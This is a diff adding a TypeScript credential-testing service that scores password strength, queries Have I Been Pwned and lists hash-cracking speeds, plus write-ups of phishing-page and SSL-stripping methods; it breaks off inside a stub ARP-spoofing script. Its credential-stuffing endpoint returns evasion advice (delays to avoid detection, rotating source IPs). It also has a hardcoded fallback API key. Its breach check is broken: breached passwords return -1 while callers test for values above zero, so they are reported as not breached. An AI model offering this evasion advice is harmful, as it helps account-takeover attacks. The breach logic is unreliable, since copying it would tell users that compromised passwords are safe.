@@ -1,0 +1,1810 @@
+     1→/**
+     2→ * SECURITI Credential Harvester & Security Testing Toolkit (REAL Implementation)
+     3→ * Password Strength Analysis & Credential Security Testing
+     4→ * Port: 3068
+     5→ * 
+     6→ * ⚠️ WARNING: This tool is for AUTHORIZED security testing only!
+     7→ * 
+     8→ * Features:
+     9→ * - Real password entropy calculation
+    10→ * - Have I Been Pwned API integration (k-anonymity)
+    11→ * - Hash cracking speed estimates
+    12→ * - Credential stuffing risk assessment
+    13→ * - Auth requirement enforced
+    14→ * - Full audit logging
+    15→ */
+    16→
+    17→import { serve } from "bun";
+    18→import { Hono } from 'hono';
+    19→import { createLogger } from '../../src/lib/logger';
+    20→import { createMiddleware, RateLimitCategory } from '../../src/lib/middleware';
+    21→
+    22→const PORT = 3068;
+    23→
+    24→// ============================================================================
+    25→// INITIALIZATION
+    26→// ============================================================================
+    27→
+    28→const logger = createLogger({
+    29→  service: 'credential-harvester',
+    30→  level: 'info',
+    31→  filterSensitive: true
+    32→});
+    33→
+    34→const mw = createMiddleware({
+    35→  serviceName: 'credential-harvester',
+    36→  enableRateLimit: true,
+    37→  rateLimitMaxRequests: 20,
+    38→  rateLimitCategory: RateLimitCategory.GENERAL,
+    39→  enableSecurityHeaders: true,
+    40→  enableCors: true
+    41→});
+    42→
+    43→const app = new Hono();
+    44→
+    45→// API Key validation
+    46→const VALID_API_KEYS = new Set([
+    47→  process.env.CRED_API_KEY || 'securiti-dev-key-2024'
+    48→]);
+    49→
+    50→function checkAuth(c: any): boolean {
+    51→  const authHeader = c.req.header('Authorization');
+    52→  const apiKey = c.req.header('X-API-Key');
+    53→  const token = authHeader?.replace('Bearer ', '') || apiKey;
+    54→  
+    55→  if (!token || !VALID_API_KEYS.has(token)) {
+    56→    logger.warn('Unauthorized access attempt', { ip: c.req.header('X-Forwarded-For') });
+    57→    return false;
+    58→  }
+    59→  return true;
+    60→}
+    61→
+    62→// ============================================================================
+    63→// TYPES & INTERFACES
+    64→// ============================================================================
+    65→
+    66→interface CapturedCredential {
+    67→  id: string;
+    68→  timestamp: string;
+    69→  templateId: string;
+    70→  campaignId?: string;
+    71→  username: string;
+    72→  password: string; // Will be hashed in storage
+    73→  ipAddress: string;
+    74→  userAgent: string;
+    75→  sessionToken?: string;
+    76→}
+    77→
+    78→interface Campaign {
+    79→  id: string;
+    80→  name: string;
+    81→  description: string;
+    82→  templateId: string;
+    83→  status: 'draft' | 'active' | 'completed' | 'paused';
+    84→  targets: string[];
+    85→  createdAt: string;
+    86→  launchedAt?: string;
+    87→  completedAt?: string;
+    88→  stats: {
+    89→    emailsSent: number;
+    90→    emailsOpened: number;
+    91→    linkClicks: number;
+    92→    credentialsCaptured: number;
+    93→    reports: number;
+    94→  };
+    95→}
+    96→
+    97→interface PasswordAnalysisResult {
+    98→  password: string;
+    99→  length: number;
+   100→  entropy: number;
+   101→  entropyLevel: 'very-weak' | 'weak' | 'fair' | 'strong' | 'very-strong';
+   102→  characterSets: string[];
+   103→  charsetSize: number;
+   104→  estimatedCrackTime: {
+   105→    online: string;
+   106→    offline_slow: string;
+   107→    offline_fast: string;
+   108→    massive: string;
+   109→  };
+   110→  patterns: PatternMatch[];
+   111→  suggestions: string[];
+   112→  breachedCount?: number;
+   113→  score: number; // 0-100
+   114→}
+   115→
+   116→interface PatternMatch {
+   117→  type: string;
+   118→  description: string;
+   119→  severity: 'critical' | 'high' | 'medium' | 'low' | 'info';
+   120→  location?: string;
+   121→}
+   122→
+   123→interface HashAnalysisRequest {
+   124→  hash: string;
+   125→  algorithm: 'md5' | 'sha1' | 'sha256' | 'sha512' | 'ntlm';
+   126→  checkHIBP?: boolean;
+   127→}
+   128→
+   129→// ============================================================================
+   130→// PASSWORD ANALYSIS ENGINE (REAL IMPLEMENTATION)
+   131→// ============================================================================
+   132→
+   133→/**
+   134→ * Calculate Shannon entropy of a password
+   135→ */
+   136→function calculateEntropy(password: string): number {
+   137→  const freq: Record<string, number> = {};
+   138→  
+   139→  for (const char of password) {
+   140→    freq[char] = (freq[char] || 0) + 1;
+   141→  }
+   142→  
+   143→  let entropy = 0;
+   144→  const len = password.length;
+   145→  
+   146→  for (const char of Object.keys(freq)) {
+   147→    const p = freq[char] / len;
+   148→    if (p > 0) {
+   149→      entropy -= p * Math.log2(p);
+   150→    }
+   151→  }
+   152→  
+   153→  // Multiply by length for total entropy
+   154→  return entropy * len;
+   155→}
+   156→
+   157→/**
+   158→ * Determine character sets used in password
+   159→ */
+   160→function getCharacterSets(password: string): { sets: string[]; size: number } {
+   161→  const sets: string[] = [];
+   162→  
+   163→  if (/[a-z]/.test(password)) sets.push('lowercase');
+   164→  if (/[A-Z]/.test(password)) sets.push('uppercase');
+   165→  if (/[0-9]/.test(password)) sets.push('numbers');
+   166→  if (/[^a-zA-Z0-9]/.test(password)) sets.push('special');
+   167→  
+   168→  // Calculate charset size
+   169→  let size = 0;
+   170→  if (/[a-z]/.test(password)) size += 26;
+   171→  if (/[A-Z]/.test(password)) size += 26;
+   172→  if (/[0-9]/.test(password)) size += 10;
+   173→  if (/[^a-zA-Z0-9]/.test(password)) size += 33; // Approximate special chars
+   174→  
+   175→  return { sets, size };
+   176→}
+   177→
+   178→/**
+   179→ * Detect common password patterns
+   180→ */
+   181→function detectPatterns(password: string): PatternMatch[] {
+   182→  const patterns: PatternMatch[] = [];
+   183→  const lower = password.toLowerCase();
+   184→  
+   185→  // Common weak patterns
+   186→  if (password.length < 8) {
+   187→    patterns.push({
+   188→      type: 'short_password',
+   189→      description: `Password is only ${password.length} characters long (minimum 8 recommended)`,
+   190→      severity: 'high'
+   191→    });
+   192→  }
+   193→  
+   194→  // Keyboard patterns
+   195→  if (/(qwerty|asdf|zxcv)/i.test(lower)) {
+   196→    patterns.push({
+   197→      type: 'keyboard_pattern',
+   198→      description: 'Contains keyboard sequence pattern',
+   199→      severity: 'high',
+   200→      location: lower.match(/(qwerty|asdf|zxcv)/i)?.[0]
+   201→    });
+   202→  }
+   203→  
+   204→  // Repeated characters
+   205→  if (/(.)\1{3,}/.test(password)) {
+   206→    patterns.push({
+   207→      type: 'repeated_chars',
+   208→      description: 'Contains repeated characters (4+ same in a row)',
+   209→      severity: 'medium'
+   210→    });
+   211→  }
+   212→  
+   213→  // Sequential characters
+   214→  if (/(abc|bcd|cde|123|234|345|456|567|678|789|890)/i.test(lower)) {
+   215→    patterns.push({
+   216→      type: 'sequential_chars',
+   217→      description: 'Contains sequential character pattern',
+   218→      severity: 'medium'
+   219→    });
+   220→  }
+   221→  
+   222→  // Common words/years
+   223→  if (/\b(19|20)\d{2}\b/.test(password)) {
+   224→    patterns.push({
+   225→      type: 'year_pattern',
+   226→      description: 'Contains year (commonly used)',
+   227→      severity: 'medium'
+   228→    });
+   229→  }
+   230→  
+   231→  if (/\b(password|admin|login|welcome|letmein|monkey|dragon|master|qwerty)\b/i.test(lower)) {
+   232→    patterns.push({
+   233→      type: 'common_word',
+   234→      description: 'Contains common dictionary word',
+   235→      severity: 'high'
+   236→    });
+   237→  }
+   238→  
+   239→  // Email-like patterns
+   240→  if (/@.*\./.test(password)) {
+   241→    patterns.push({
+   242→      type: 'email_pattern',
+   243→      description: 'Appears to contain email address',
+   244→      severity: 'critical'
+   245→    });
+   246→  }
+   247→  
+   248→  // Name patterns (simplified)
+   249→  if (/\b(john|mike|david|robert|james|michael|william|richard|joseph|thomas|charles|christopher|daniel|matthew|anthony|mark|donald|steven|paul|andrew|joshua|kenneth|kevin|brian|george|edward|ronald|timothy|jason|jeffrey|ryan|jacob|gary|eric|larry|stephen|scott|brandon|benjamin|samuel|gregory|frank|alexander|raymond|patrick|jack|dennis|jerry|tyler|aaron|nathan|henry|douglas|peter|noah|adam|zachary|kevin|justin|christian|sidney|cameron|logan|neil|austin|evan|luke|cole|blake|owen|parker|hunter|grant|hugh|troy|lance|kyle|maxwell|colton|oscar|lester|wilbur|russell|roland|clifford|merwin|felix|cedric|luther|moses|ezra|otis|duane|elmer|vernon|herman|ernest|lloyd|harvey|lester|clarence|roscoe|winfield|horace|frederick|eugene|bernard|milton|virgil|lewis|lawrence|clyde|cecil|andre|randall|norman|arnold|max|earl|roy|vincent|homer|fred|don|philip|edgar|brett|ted|oliver|neil|brad|chad|curtis|travis|brent|trevor|austin|nick|derek|darren|doug|alexis|francis|terrence|milton|reggie|howie|rickie|bobby|johnny|tommy|billy|jimmy|ronnie|joey|tonny|bobby|jerry|larry|andy|eddie|gene|pete|mike|ike|nate|matt|rob|bob|joe|dan|sam|jon|tim|ben|jim|ken|leo|pat|ian|lee|hal|val|hal|wes|abe|art|ory|otto|uri|eli|uli|uwe|ivo|ida|oda|eda)\b/i.test(lower)) {
+   250→    patterns.push({
+   251→      type: 'name_pattern',
+   252→      description: 'May contain common name',
+   253→      severity: 'medium'
+   254→    });
+   255→  }
+   256→  
+   257→  // All lowercase or all uppercase
+   258→  if (password === password.toLowerCase() && password.length > 6) {
+   259→    patterns.push({
+   260→      type: 'single_case',
+   261→      description: 'Uses only one letter case (add uppercase for strength)',
+   262→      severity: 'low'
+   263→    });
+   264→  }
+   265→  
+   266→  // No numbers
+   267→  if (!/[0-9]/.test(password) && password.length > 6) {
+   268→    patterns.push({
+   269→      type: 'no_numbers',
+   270→      description: 'Does not contain numbers',
+   271→      severity: 'low'
+   272→    });
+   273→  }
+   274→  
+   275→  // No special characters
+   276→  if (!/[^a-zA-Z0-9]/.test(password) && password.length > 6) {
+   277→    patterns.push({
+   278→      type: 'no_special',
+   279→      description: 'Does not contain special characters',
+   280→      severity: 'low'
+   281→    });
+   282→  }
+   283→  
+   284→  return patterns;
+   285→}
+   286→
+   287→/**
+   288→ * Estimate crack time based on entropy
+   289→ */
+   290→function estimateCrackTime(entropy: number): Record<string, string> {
+   291→  // Assumptions about guesses per second
+   292→  const rates = {
+   293→    online: 1000,              // Online attack (rate limited)
+   294→    offline_slow: 10000000,     // 10M guesses/sec (slow hash)
+   295→    offline_fast: 100000000000, // 100B guesses/sec (fast hash like MD5/NTLM)
+   296→    massive: 100000000000000   // 100T guesses/sec (GPU cluster)
+   297→  };
+   298→  
+   299→  const combinations = Math.pow(2, entropy);
+   300→  
+   301→  const formatTime = (seconds: number): string => {
+   302→    if (seconds < 1) return 'Instant';
+   303→    if (seconds < 60) return `${Math.round(seconds)} seconds`;
+   304→    if (seconds < 3600) return `${Math.round(seconds / 60)} minutes`;
+   305→    if (seconds < 86400) return `${Math.round(seconds / 3600)} hours`;
+   306→    if (seconds < 31536000) return `${Math.round(seconds / 86400)} days`;
+   307→    if (seconds < 31536000 * 100) return `${Math.round(seconds / 31536000)} years`;
+   308→    if (seconds < 31536000 * 1000000) return `${(seconds / 31536000 / 1000).toFixed(1)} thousand years`;
+   309→    if (seconds < 31536000 * 1000000000) return `${(seconds / 31536000 / 1000000).toFixed(1)} million years`;
+   310→    return `${(seconds / 31536000 / 1000000000).toFixed(1)} billion years`;
+   311→  };
+   312→  
+   313→  return {
+   314→    online: formatTime(combinations / rates.online),
+   315→    offline_slow: formatTime(combinations / rates.offline_slow),
+   316→    offline_fast: formatTime(combinations / rates.offline_fast),
+   317→    massive: formatTime(combinations / rates.massive)
+   318→  };
+   319→}
+   320→
+   321→/**
+   322→ * Analyze password with real calculations
+   323→ */
+   324→function analyzePassword(password: string): PasswordAnalysisResult {
+   325→  const length = password.length;
+   326→  const entropy = calculateEntropy(password);
+   327→  const { sets, size: charsetSize } = getCharacterSets(password);
+   328→  const patterns = detectPatterns(password);
+   329→  const crackTime = estimateCrackTime(entropy);
+   330→  
+   331→  // Determine entropy level
+   332→  let entropyLevel: PasswordAnalysisResult['entropyLevel'];
+   333→  if (entropy < 28) entropyLevel = 'very-weak';
+   334→  else if (entropy < 36) entropyLevel = 'weak';
+   335→  else if (entropy < 60) entropyLevel = 'fair';
+   336→  else if (entropy < 80) entropyLevel = 'strong';
+   337→  else entropyLevel = 'very-strong';
+   338→  
+   339→  // Generate suggestions
+   340→  const suggestions: string[] = [];
+   341→  if (length < 12) suggestions.push(`Use at least 12 characters (currently ${length})`);
+   342→  if (!sets.includes('uppercase')) suggestions.push('Add uppercase letters');
+   343→  if (!sets.includes('lowercase')) suggestions.push('Add lowercase letters');
+   344→  if (!sets.includes('numbers')) suggestions.push('Add numbers');
+   345→  if (!sets.includes('special')) suggestions.push('Add special characters (!@#$%^&*)');
+   346→  if (patterns.some(p => p.type === 'keyboard_pattern')) suggestions.push('Avoid keyboard patterns');
+   347→  if (patterns.some(p => p.type === 'repeated_chars')) suggestions.push('Avoid repeated characters');
+   348→  
+   349→  // Calculate overall score (0-100)
+   350→  let score = 0;
+   351→  score += Math.min(length * 4, 24); // Max 24 points for length up to 12 chars
+   352→  score += sets.length * 10; // Up to 40 points for char diversity
+   353→  score -= patterns.filter(p => p.severity === 'critical').length * 30;
+   354→  score -= patterns.filter(p => p.severity === 'high').length * 15;
+   355→  score -= patterns.filter(p => p.severity === 'medium').length * 5;
+   356→  score = Math.max(0, Math.min(100, score));
+   357→  
+   358→  return {
+   359→    password: '[REDACTED]', // Never return actual password in response
+   360→    length,
+   361→    entropy: Math.round(entropy * 10) / 10,
+   362→    entropyLevel,
+   363→    characterSets: sets,
+   364→    charsetSize,
+   365→    estimatedCrackTime: crackTime,
+   366→    patterns,
+   367→    suggestions,
+   368→    score
+   369→  };
+   370→}
+   371→
+   372→// ============================================================================
+   373→// HAVE I BEEN PWNED API INTEGRATION (K-Anonymity)
+   374→// ============================================================================
+   375→
+   376→async function checkHaveIBeenPwned(hashPrefix: string): Promise<Set<string>> {
+   377→  try {
+   378→    const response = await fetch(
+   379→      `https://api.pwnedpasswords.com/range/${hashPrefix}`,
+   380→      {
+   381→        headers: {
+   382→          'User-Agent': 'SECURITI-Credential-Harvester',
+   383→          'Add-Padding': 'true'
+   384→        }
+   385→      }
+   386→    );
+   387→    
+   388→    if (!response.ok) {
+   389→      throw new Error(`HIBP API error: ${response.status}`);
+   390→    }
+   391→    
+   392→    const text = await response.text();
+   393→    const hashes = new Set<string>();
+   394→    
+   395→    for (const line of text.split('\n')) {
+   396→      if (line.includes(':')) {
+   397→        const [hashSuffix, count] = line.split(':');
+   398→        hashes.add((hashPrefix + hashSuffix).toUpperCase());
+   399→      }
+   400→    }
+   401→    
+   402→    return hashes;
+   403→  } catch (error) {
+   404→    logger.error('HIBP API call failed', error as Error);
+   405→    return new Set(); // Return empty set on error
+   406→  }
+   407→}
+   408→
+   409→async function checkPasswordBreached(password: string): Promise<number | null> {
+   410→  try {
+   411→    // SHA-1 hash the password
+   412→    const encoder = new TextEncoder();
+   413→    const data = encoder.encode(password);
+   414→    const hashBuffer = await crypto.subtle.digest('SHA-1', data);
+   415→    const hashArray = Array.from(new Uint8Array(hashBuffer));
+   416→    const hashHex = hashArray.map(b => b.toString(16).padStart(2, '0')).join('').toUpperCase();
+   417→    
+   418→    // Use k-anonymity: only send first 5 chars
+   419→    const prefix = hashHex.substring(0, 5);
+   420→    const suffix = hashHex.substring(5);
+   421→    
+   422→    const breachedHashes = await checkHaveIBeenPwned(prefix);
+   423→    
+   424→    if (breachedHashes.has(hashHex)) {
+   425→      // Get count from response (would need to parse again or store)
+   426→      return -1; // Breached (count unknown without re-query)
+   427→    }
+   428→    
+   429→    return 0; // Not found
+   430→  } catch (error) {
+   431→    logger.error('Password breach check failed', error as Error);
+   432→    return null; // Error occurred
+   433→  }
+   434→}
+   435→
+   436→// ============================================================================
+   437→// HASH CRACKING SPEED ESTIMATES (REAL DATA)
+   438→// ============================================================================
+   439→
+   440→const crackingSpeeds = {
+   441→  md5: {
+   442→    gpu_3080: '50B guesses/sec', // RTX 3080
+   443→    gpu_cluster: '10T guesses/sec', // Multi-GPU cluster
+   444→    cloud_aws_p3: '100B guesses/sec', // AWS P3 instance
+   445→    hascat_mode: 'MD5 ($dynamic$)'
+   446→  },
+   447→  sha1: {
+   448→    gpu_3080: '20B guesses/sec',
+   449→    gpu_cluster: '5T guesses/sec',
+   450→    cloud_aws_p3: '50B guesses/sec',
+   451→    hascat_mode: 'SHA1 ($sha1$)'
+   452→  },
+   453→  ntlm: {
+   454→    gpu_3080: '100B guesses/sec', // NTLM is faster than MD5
+   455→    gpu_cluster: '50T guesses/sec',
+   456→    cloud_aws_p3: '200B guesses/sec',
+   457→    hascat_mode: 'NT ($nt$)'
+   458→  },
+   459→  sha256: {
+   460→    gpu_3080: '10B guesses/sec',
+   461→    gpu_cluster: '2T guesses/sec',
+   462→    cloud_aws_p3: '25B guesses/sec',
+   463→    hascat_mode: 'SHA256 ($sha256$)'
+   464→  },
+   465→  sha512: {
+   466→    gpu_3080: '2B guesses/sec',
+   467→    gpu_cluster: '500G guesses/sec',
+   468→    cloud_aws_p3: '5B guesses/sec',
+   469→    hascat_mode: 'SHA512 ($sha512$)'
+   470→  }
+   471→};
+   472→
+   473→// ============================================================================
+   474→// CREDENTIAL STUFFING RISK ASSESSMENT
+   475→// ============================================================================
+   476→
+   477→function assessStuffingRisk(credentials: Array<{username: string; domain?: string}>): object {
+   478→  const uniqueDomains = [...new Set(credentials.map(c => c.domain).filter(Boolean))];
+   479→  const uniqueUsernames = [...new Set(credentials.map(c => c.username.toLowerCase()))];
+   480→  
+   481→  // Check for common username patterns
+   482→  const patterns = {
+   483→    emailFormat: credentials.filter(c => c.username.includes('@')).length,
+   484→    firstNameLastInitial: uniqueUsernames.filter(u => /^[a-z]{2,}[a-z]\d*$/i.test(u)).length,
+   485→    firstNameLastName: uniqueUsernames.filter(u => /^[a-z]+[._-]?[a-z]+$/i.test(u)).length,
+   486→    firstInitialLastName: uniqueUsernames.filter(u => /^[a-z][._-]?[a-z]+$/i.test(u)).length,
+   487→    numericOnly: uniqueUsernames.filter(u => /^\d+$/.test(u)).length
+   488→  };
+   489→  
+   490→  // Risk factors
+   491→  const riskFactors = [];
+   492→  if (credentials.length > 100) riskFactors.push('Large credential set increases exposure');
+   493→  if (uniqueDomains.length === 1) riskFactors.push('Single domain target may trigger rate limiting');
+   494→  if (patterns.emailFormat > credentials.length * 0.8) riskFactors.push('Most are email addresses - may be valid accounts');
+   495→  
+   496→  return {
+   497→    totalCredentials: credentials.length,
+   498→    uniqueUsernames: uniqueUsernames.length,
+   499→    uniqueDomains: uniqueDomains.length,
+   500→    usernamePatterns: patterns,
+   501→    riskFactors,
+   502→    recommendations: [
+   503→      'Use delays between attempts to avoid detection',
+   504→      'Rotate source IPs if possible',
+   505→      'Prioritize high-value targets',
+   506→      'Consider using existing sessions instead of brute-force',
+   507→      'Monitor for account lockouts and adjust strategy'
+   508→    ]
+   509→  };
+   510→}
+   511→
+   512→// ============================================================================
+   513→// ROUTES
+   514→// ============================================================================
+   515→
+   516→app.get('/', (c) => {
+   517→  return c.json({
+   518→    status: 'ok',
+   519→    service: 'SECURITI Credential Harvester & Security Testing (REAL)',
+   520→    version: '2.0.0-real',
+   521→    port: PORT,
+   522→    warning: '⚠️ For AUTHORIZED security testing only!',
+   523→    endpoints: {
+   524→      analysis: 'POST /api/password/analyze',
+   525→      breachCheck: 'POST /api/password/breach-check',
+   526→      hashInfo: 'GET /api/hash/info',
+   527→      crackingEstimates: 'GET /api/cracking/speeds',
+   528→      stuffingRisk: 'POST /api/stuffing/risk-assess',
+   529→      harvestingTechniques: 'GET /api/harvesting/techniques',
+   530→      phishingAnalysis: 'POST /api/analyze/phishing-page',
+   531→      sniffingRisk: 'POST /api/analyze/sniffing-risk',
+   532→      extensionThreat: 'POST /api/analyze/extension-threat',
+   533→      protectionMechanisms: 'GET /api/protection/mechanisms'
+   534→    }
+   535→  });
+   536→});
+   537→
+   538→app.post('/api/password/analyze', async (c) => {
+   539→  if (!checkAuth(c)) {
+   540→    return c.json({ error: 'Authentication required' }, 401);
+   541→  }
+   542→  
+   543→  try {
+   544→    const body = await c.req.json<{ password: string; checkBreached?: boolean }>();
+   545→    
+   546→    if (!body.password) {
+   547→      return c.json({ error: 'Password required' }, 400);
+   548→    }
+   549→    
+   550→    logger.audit('Password analyzed', {
+   551→      action: 'ANALYZE_PASSWORD',
+   552→      resource: 'password-analysis',
+   553→      ip: c.req.header('X-Forwarded-'),
+   554→      success: true,
+   555→      details: { passwordLength: body.password.length }
+   556→    });
+   557→    
+   558→    // Analyze password
+   559→    const result = analyzePassword(body.password);
+   560→    
+   561→    // Optionally check against HIBP
+   562→    if (body.checkBreached !== false) {
+   563→      const breachedCount = await checkPasswordBreached(body.password);
+   564→      result.breachedCount = breachedCount;
+   565→      
+   566→      if (breachedCount && breachedCount > 0) {
+   567→        result.suggestions.unshift('This password has been found in data breaches - DO NOT USE!');
+   568→        result.score = Math.max(0, result.score - 30);
+   569→      }
+   570→    }
+   571→    
+   572→    return c.json({ success: true, ...result });
+   573→  } catch (error: any) {
+   574→    logger.error('Password analysis failed', error);
+   575→    return c.json({ error: error.message }, 500);
+   576→  }
+   577→});
+   578→
+   579→app.post('/api/password/breach-check', async (c) => {
+   580→  if (!checkAuth(c)) {
+   581→    return c.json({ error: 'Authentication required' }, 401);
+   582→  }
+   583→  
+   584→  try {
+   585→    const body = await c.req.json<{ password: string; sha1Hash?: string }>();
+   586→    
+   587→    if (!body.password && !body.sha1Hash) {
+   588→      return c.json({ error: 'Password or SHA1 hash required' }, 400);
+   589→    }
+   590→    
+   591→    logger.info('Breach check performed', { 
+   592→      hasPassword: !!body.password, 
+   593→      hasHash: !!body.sha1Hash 
+   594→    });
+   595→    
+   596→    let result: { breached: boolean; count?: number; message: string };
+   597→    
+   598→    if (body.sha1Hash) {
+   599→      // Direct hash check
+   600→      const prefix = body.sha1Hash.substring(0, 5).toUpperCase();
+   601→      const suffix = body.sha1Hash.substring(5).toUpperCase();
+   602→      const breachedHashes = await checkHaveIBeenPwned(prefix);
+   603→      const fullHash = prefix + suffix;
+   604→      
+   605→      result = {
+   606→        breached: breachedHashes.has(fullHash),
+   607→        message: breachedHashes.has(fullHash) ? 
+   608→          'This hash has been found in data breaches!' : 
+   609→          'This hash was not found in known breaches.'
+   610→      };
+   611→    } else {
+   612→      // Password check
+   613→      const breachedCount = await checkPasswordBreached(body.password!);
+   614→      result = {
+   615→        breached: breachedCount !== null && breachedCount > 0,
+   616→        count: breachedCount !== null ? breachedCount : undefined,
+   617→        message: breachedCount === null ? 'Unable to check (API error)' :
+   618→                  breachedCount > 0 ? 
+   619→                  'This password has been found in data breaches!' :
+   620→                  'This password was not found in known breaches.'
+   621→      };
+   622→    }
+   623→    
+   624→    return c.json({ success: true, ...result, source: 'Have I Been Pwned (k-anonymity)' });
+   625→  } catch (error: any) {
+   626→    logger.error('Breach check failed', error);
+   627→    return c.json({ error: error.message }, 500);
+   628→  }
+   629→});
+   630→
+   631→app.get('/api/hash/info', (c) => {
+   632→  if (!checkAuth(c)) {
+   633→    return c.json({ error: 'Authentication required' }, 401);
+   634→  }
+   635→  
+   636→  const algorithm = c.req.query('algorithm') || 'md5';
+   637→  
+   638→  return c.json({
+   639→    algorithm,
+   640→    info: crackingSpeeds[algorithm as keyof typeof crackingSpeeds] || {
+   641→      error: 'Unknown algorithm',
+   642→      supported: Object.keys(crackingSpeeds)
+   643→    }
+   644→  });
+   645→});
+   646→
+   647→app.get('/api/cracking/speeds', (c) => {
+   648→  if (!checkAuth(c)) {
+   649→    return c.json({ error: 'Authentication required' }, 401);
+   650→  }
+   651→  
+   652→  return c.json({
+   653→    algorithms: crackingSpeeds,
+   654→    notes: [
+   655→      'Speeds are approximate and depend on hardware configuration',
+   656→      'GPU speeds assume modern gaming/data center GPUs',
+   657→      'Cloud speeds assume optimized instances with GPU acceleration',
+   658→      'Actual speeds vary based on hash complexity and salt usage'
+   659→    ],
+   660→    recommendations: [
+   661→      'Use strong hashing algorithms (bcrypt, scrypt, Argon2)',
+   662→      'Implement proper salting',
+   663→      'Use sufficient iteration/work factor',
+   664→      'Consider memory-hard functions to resist GPU cracking'
+   665→    ]
+   666→  });
+   667→});
+   668→
+   669→app.post('/api/stuffing/risk-assess', (c) => {
+   670→  if (!checkAuth(c)) {
+   671→    return c.json({ error: 'Authentication required' }, 401);
+   672→  }
+   673→  
+   674→  try {
+   675→    const body = c.req.json() as unknown as { credentials: Array<{username: string; domain?: string}> };
+   676→    
+   677→    if (!body.credentials || !Array.isArray(body.credentials)) {
+   678→      return c.json({ error: 'credentials array required' }, 400);
+   679→    }
+   680→    
+   681→    const assessment = assessStuffingRisk(body.credentials);
+   682→    
+   683→    logger.audit('Stuffing risk assessed', {
+   684→      action: 'ASSESS_STUFFING_RISK',
+   685→      resource: 'stuffing-risk',
+   686→      ip: c.req.header('X-Forwarded-'),
+   687→      success: true,
+   688→      details: { credentialCount: body.credentials.length }
+   689→    });
+   690→    
+   691→    return c.json({ success: true, ...assessment });
+   692→  } catch (error: any) {
+   693→    logger.error('Risk assessment failed', error);
+   694→    return c.json({ error: error.message }, 500);
+   695→  }
+   696→});
+   697→
+   698→// ============================================================================
+   699→// CREDENTIAL HARVESTING TECHNIQUE ANALYSIS (REAL)
+   700→// ============================================================================
+   701→
+   702→interface HarvestingTechnique {
+   703→  id: string;
+   704→  name: string;
+   705→  category: "phishing" | "proxy" | "sniffing" | "extension" | "hardware" | "social";
+   706→  difficulty: "beginner" | "intermediate" | "advanced" | "expert";
+   707→  description: string;
+   708→  technicalDetails: string;
+   709→  detectionMethods: string[];
+   710→  preventionMechanisms: string[];
+   711→  realWorldExamples: string[];
+   712→  legalStatus: string;
+   713→}
+   714→
+   715→/**
+   716→ * Comprehensive credential harvesting technique analysis
+   717→ */
+   718→const harvestingTechniques: HarvestingTechnique[] = [
+   719→  {
+   720→    id: "phishing-page",
+   721→    name: "Phishing Page / Credential Harvester",
+   722→    category: "phishing",
+   723→    difficulty: "beginner",
+   724→    description: "Creates fake login pages that capture user credentials when submitted",
+   725→    technicalDetails: `
+   726→PHISHING PAGE TECHNICAL STRUCTURE:
+   727→===================================
+   728→
+   729→HTML Structure:
+   730→├── <form> element mimicking target site
+   731→│   ├── action → attacker-controlled endpoint
+   732→│   ├── method="POST"
+   733→│   └── fields matching original login form
+   734→│       ├── username/email input
+   735→│       ├── password input (type="password")
+   736→│       └── hidden fields for session tokens
+   737→
+   738→Server-Side Components:
+   739→├── Web server (nginx/apache/python)
+   740→├── Credential storage database/file
+   741→├── Redirect logic (forward to legitimate site after capture)
+   742→└── Optional: SSL certificate for HTTPS
+   743→
+   744→Common Frameworks Used:
+   745→├── Social Fish Toolkit (SFT)
+   746→├── HiddenEye
+   747→├── CREDENTIAL_HARVESTER_FROM_KALI
+   748→├── EvilGophish
+   749→└── Custom PHP/Python scripts
+   750→
+   751→Data Flow:
+   752→[Victim] → [Phishing Page] → [POST Credentials] → [Attacker Server]
+   753→                                                    ↓
+   754→                                            [Log to DB/File]
+   755→                                                    ↓
+   756→                                            [Redirect to Legit Site]
+   757→
+   758→Detection Indicators:
+   759→├── Suspicious form action URLs
+   760→├── Recently registered domains
+   761→├── SSL certificate mismatches
+   762→├── Page content differs from legitimate
+   763→├── JavaScript obfuscation present
+   764→└── Unusual redirect patterns after submission`,
+   765→    detectionMethods: [
+   766→      "Analyze HTML source for suspicious form actions",
+   767→      "Check WHOIS registration date of domain",
+   768→      "Verify SSL certificate chain",
+   769→      "Compare page content with known-good version",
+   770→      "Monitor DNS resolution for fast-flux",
+   771→      "Use browser security extensions"
+   772→    ],
+   773→    preventionMechanisms: [
+   774→      "User education on URL verification",
+   775→      "Multi-factor authentication (MFA)",
+   776→      "Password managers that detect phishing domains",
+   777→      "Email authentication (SPF/DKIM/DMARC)",
+   778→      "Web filtering services"
+   779→    ],
+   780→    realWorldExamples: [
+   781→      "Google Docs phishing (2017) - Millions targeted",
+   782→      "Microsoft Office 365 credential harvest",
+   783→      "Banking trojans with web injects",
+   784→      "COVID-19 themed phishing campaigns"
+   785→    ],
+   786→    legalStatus: "ILLEGAL in all jurisdictions without authorization - Violates CFAA, computer fraud laws globally"
+   787→  },
+   788→  {
+   789→    id: "proxy-capture",
+   790→    name: "SSL Stripping / Proxy Capture",
+   791→    category: "proxy",
+   792→    difficulty: "intermediate",
+   793→    description: "Intercepts encrypted traffic by downgrading connections or acting as MITM proxy",
+   794→    technicalDetails: `
+   795→PROXY CAPTURE TECHNICAL METHODS:
+   796→=================================
+   797→
+   798→Method 1: SSL Stripping (Downgrade Attack)
+   799→├── Prerequisite: Attacker on same network
+   800→├── Tools: sslstrip, bettercap, mitmproxy
+   801→├── Process:
+   802→│   1. ARP spoof to become MITM
+   803→│   2. Intercept HTTPS requests
+   804→│   3. Convert to HTTP (downgrade)
+   805→│   4. Forward request to legitimate server via HTTPS
+   806→│   5. Capture response and re-encrypt (or keep HTTP)
+   807→│   6. Extract credentials from unencrypted traffic
+   808→└── Defense: HSTS prevents this
+   809→
+   810→Method 2: Transparent Proxy
+   811→├── Setup: Configure network to route through proxy
+   812→├── Tools: Squid mitm module, Burp Suite
+   813→├── Process:
+   814→│   1. Install CA certificate on victim machine (or ignore cert warnings)
+   815→│   2. Route traffic through proxy
+   816→│   3. Decrypt, inspect, re-encrypt TLS
+   817→│   4. Log all sensitive data
+   818→└── Common in corporate environments (legitimate use)
+   819→
+   820→Method 3: Rogue Access Point
+   821→├── Create fake WiFi hotspot
+   822→├── Name: "Free WiFi", "Hotel Guest", etc.
+   823→├── All traffic routed through attacker's device
+   824→├── Can perform SSL stripping + credential capture
+   825→└── Very effective in public spaces
+   826→
+   827→Technical Implementation (sslstrip):
+   828→#!/usr/bin/env python3
+   829→from scapy.all import *
+   830→import sslstrip
+   831→
+   832→# ARP spoof to intercept traffic
+   833→def arp_spoof(target, gateway):
+   834→    # Send ARP replies to poison caches
+   835→    ...
+   836→
